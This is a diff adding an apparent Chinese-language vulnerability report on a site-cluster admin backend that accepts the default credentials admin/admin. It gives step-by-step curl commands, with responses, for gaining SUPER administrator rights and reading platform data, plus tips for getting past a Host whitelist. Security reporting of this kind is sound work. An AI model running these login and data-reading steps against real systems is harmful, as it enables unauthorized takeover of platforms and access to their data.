@@ -1,0 +1,40 @@
+# 站群中台管理后台弱凭据 admin/admin → SUPER 平台管理员全权限接管
+
+## 前置条件
+- 无任何前置条件：登录接口 /api/auth/login 无验证码、无用户名枚举、无登录锁定。
+- 用户名直接以 email 字段填裸用户名 `admin`（无需完整邮箱域名）。
+
+## 复现步骤
+1) 确认登录面（接口前缀恒为 /api/{auth,sites,admin-users}，可用前端 bundle 提取接口清单）。
+2) 错误凭据对照（可选，确认无验证码/无枚举）：
+   curl -sk -X POST -H "Content-Type: application/json" \
+     --data '{"email":"admin@<target-domain>","password":"wrongpass123"}' \
+     https://TARGET/api/auth/login
+   → HTTP/2 401 {"statusCode":401,"message":"账号或密码错误","error":"Unauthorized"}
+3) 弱凭据登录（email 字段直接填裸用户名 admin）：
+   curl -sk -X POST -H "Content-Type: application/json" \
+     --data '{"email":"admin","password":"admin"}' \
+     https://TARGET/api/auth/login
+   → HTTP/2 201
+     {"token":"<REDACTED>","expiresAt":"...","user":{"email":"admin","name":"平台管理员","role":"SUPER","siteId":null,"permissions":["READ","WRITE","REVIEW","FINANCE","EXPORT"]}}
+4) 验证 token 与身份：
+   curl -sk -H "Authorization: Bearer <token>" https://TARGET/api/auth/me
+   → {"id":"...","email":"admin","name":"平台管理员","role":"SUPER",...}
+5) 用 SUPER 权限读平台数据：
+   curl -sk -H "Authorization: Bearer <token>" https://TARGET/api/sites
+   → 返回全平台站点运营配置（site code / publicName / registrations[].identifier 域名）
+   curl -sk -H "Authorization: Bearer <token>" https://TARGET/api/admin-users
+   → {"items":[{"email":"admin","name":"平台管理员","role":"SUPER",...}],"total":1}
+
+## 判据
+- 成功 = HTTP 201 且响应体 user.role=SUPER、permissions 含 READ/WRITE/REVIEW/FINANCE/EXPORT。
+- 失败 = HTTP 401 {"statusCode":401,"message":"账号或密码错误"}（错误口令与不存在用户同响应，无枚举）。
+
+## 常见失败原因
+- email 填成完整邮箱域名（admin@xxx）导致 401 → 本接口 username 字段直接填裸用户名 admin。
+- 漏带 Content-Type: application/json → 服务端解析失败。
+- 后续受保护接口漏 Authorization: Bearer <token> → 401。
+- IP 直连被拒（Origin/Host 白名单）→ 用真实域名 + 正确 SNI/Host 重发。
+
+## 影响
+SUPER 为平台管理员角色（permissions 含 READ/WRITE/REVIEW/FINANCE/EXPORT），可读写站点/剧目/媒资/管理员/系统设置，等于完全接管多站内容管理平台。
